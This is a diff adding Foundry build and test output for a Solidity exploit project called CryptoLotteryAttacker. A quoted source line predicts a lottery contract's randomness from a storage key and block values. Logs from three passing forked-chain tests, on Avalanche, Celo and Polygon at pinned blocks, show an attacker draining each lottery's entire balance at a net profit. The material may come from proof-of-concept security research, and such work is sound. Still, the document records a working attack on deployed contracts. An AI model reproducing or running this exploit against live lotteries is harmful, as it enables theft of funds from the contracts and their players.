@@ -1,0 +1,71 @@
+Compiling 2 files with Solc 0.8.20
+Solc 0.8.20 finished in 1.35s
+Compiler run successful with warnings:
+Warning (8417): Since the VM version paris, "difficulty" was replaced by "prevrandao", which now returns a random number based on the beacon chain.
+  --> src/CryptoLotteryAttacker.sol:35:69:
+   |
+35 |                 uint256 r = uint256(keccak256(abi.encodePacked(key, block.difficulty, block.timestamp, block.coinbase)));
+   |                                                                     ^^^^^^^^^^^^^^^^
+
+Warning (6321): Unnamed return variable can remain unassigned when the function is called when "DeployHelper95f1df45aad43c3a358fda78991fd1e68adad83ee8322637645c63c2c41a868a" is the most derived contract. Add an explicit return with value to all non-reverting code paths or name the variable.
+  --> src/CryptoLotteryAttacker.sol:29:18:
+   |
+29 |         returns (uint256[6] memory)
+   |                  ^^^^^^^^^^^^^^^^^
+
+Warning (2018): Function state mutability can be restricted to pure
+  --> test/Exploit.t.sol:21:5:
+   |
+21 |     function assertEq(uint256 a, uint256 b, string memory err) internal {
+   |     ^ (Relevant source part starts here and spans across multiple lines).
+
+Warning (2018): Function state mutability can be restricted to pure
+  --> test/Exploit.t.sol:24:5:
+   |
+24 |     function assertGt(uint256 a, uint256 b, string memory err) internal {
+   |     ^ (Relevant source part starts here and spans across multiple lines).
+
+
+Ran 3 tests for test/Exploit.t.sol:ExploitTest
+[PASS] test_avalanche_exploit() (gas: 1479267)
+Logs:
+  chainId: 43114
+  pinned block: 104415588
+  lottery balance before: 100000000000000000
+  _secret_key slot 30: 0
+  _ticket_price: 50000000000000000
+  payout (tier 7): 500000000000000000
+  attacker spent (ticket + topup): 400000000000000000
+  attacker received: 500000000000000000
+  lottery balance after: 0
+  attacker net profit: 100000000000000000
+
+[PASS] test_celo_exploit() (gas: 1449791)
+Logs:
+  chainId: 42220
+  pinned block: 86693844
+  lottery balance before: 1000000000000000000
+  _secret_key slot 30: 0
+  _ticket_price: 1000000000000000000
+  payout (tier 7): 10000000000000000000
+  attacker spent (ticket + topup): 9000000000000000000
+  attacker received: 10000000000000000000
+  lottery balance after: 0
+  attacker net profit: 1000000000000000000
+
+[PASS] test_polygon_exploit() (gas: 1455733)
+Logs:
+  chainId: 137
+  pinned block: 99926046
+  lottery balance before: 5840000000000000000
+  _secret_key slot 30: 102
+  _ticket_price: 1000000000000000000
+  payout (tier 7): 10000000000000000000
+  attacker spent (ticket + topup): 4160000000000000000
+  attacker received: 10000000000000000000
+  lottery balance after: 0
+  attacker net profit: 5840000000000000000
+
+Suite result: ok. 3 passed; 0 failed; 0 skipped; finished in 83.66s (102.81s CPU time)
+
+Ran 1 test suite in 83.66s (83.66s CPU time): 3 tests passed, 0 failed, 0 skipped (3 total tests)
